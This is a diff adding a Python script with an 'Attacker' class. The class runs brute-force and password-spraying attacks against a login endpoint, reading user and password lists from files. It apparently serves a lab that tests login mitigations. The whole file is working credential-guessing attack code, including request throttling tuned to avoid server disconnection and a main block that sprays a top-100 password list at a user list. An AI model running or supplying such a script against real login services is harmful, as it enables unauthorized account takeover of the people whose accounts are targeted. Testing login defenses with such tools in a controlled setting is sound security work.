@@ -1,0 +1,77 @@
+import time
+
+from config import *
+from loguru import logger
+from login import Login
+from tqdm import tqdm
+
+
+class Attacker:
+    DEFAULT_MAX_ATTEMPTS = 50000
+    TIMEOUT = 2  # in hours TODO (EA) implement
+    SLEEP_BETWEEN_ATTEMPTS = 0.0009  # needed so server doesn't disconnect from too high amount of requests
+
+    def __init__(self, mitigations=MITIGATIONS, max_attempts=DEFAULT_MAX_ATTEMPTS, timeout=TIMEOUT,
+                 login_endpoint=LOGIN_ENDPOINT):
+        self.mitigations = mitigations
+        self.max_attempts = max_attempts
+        self.timeout = timeout
+        self.login_endpoint = login_endpoint
+
+    def bf_user(self, username, password_list):
+        result = False
+        for password in password_list[:self.max_attempts]:
+            result = Login.attempt_login(username, password, self.login_endpoint, self.mitigations)
+            time.sleep(self.SLEEP_BETWEEN_ATTEMPTS)
+
+            if result:
+                logger.success(f"Brute Forced {username} with password {password}")
+                break
+
+        return result
+
+    def spray_password(self, password, user_list):
+        result = False
+        for username in user_list[:self.max_attempts]:
+            result = Login.attempt_login(username, password, self.login_endpoint, self.mitigations)
+            time.sleep(self.SLEEP_BETWEEN_ATTEMPTS)
+
+            if result:
+                logger.success(f"Sprayed {password} on user {username}!")
+                break
+
+        return result
+
+    def bf_attack(self, users_file, passwords_file):
+        users = self.read_users(users_file)
+        passwords = self.read_passwords(passwords_file)
+
+        logger.info(f"Attempting to Brute-Force {len(users)} users with {len(passwords)} passwords")
+        for user in tqdm(users):
+            self.bf_user(user, passwords)
+
+    def spray_attack(self, users_file, passwords_file):
+        users = self.read_users(users_file)
+        passwords = self.read_passwords(passwords_file)
+
+        logger.info(f"Attempting to Brute-Force {len(users)} users with {len(passwords)} passwords")
+        for password in tqdm(passwords):
+            self.spray_password(password, users)
+
+    def read_users(self, users_file):
+        with open(users_file, "r") as f:
+            users = f.read().split('\n')
+
+        logger.info(f"Read {len(users)} users from {users_file}")
+        return users
+
+    def read_passwords(self, passwords_file):
+        with open(passwords_file, "r") as f:
+            passwords = f.read().split('\n')
+
+        logger.info(f"Read {len(passwords)} passwords from {passwords_file}")
+        return passwords
+
+if __name__ == "__main__":
+    attacker = Attacker()
+    attacker.spray_attack(r"C:\Users\eyala\Desktop\PAMA\PAMA-20940\data_files\users", r"C:\Users\eyala\Desktop\PAMA\PAMA-20940\data_files\top_100_password")
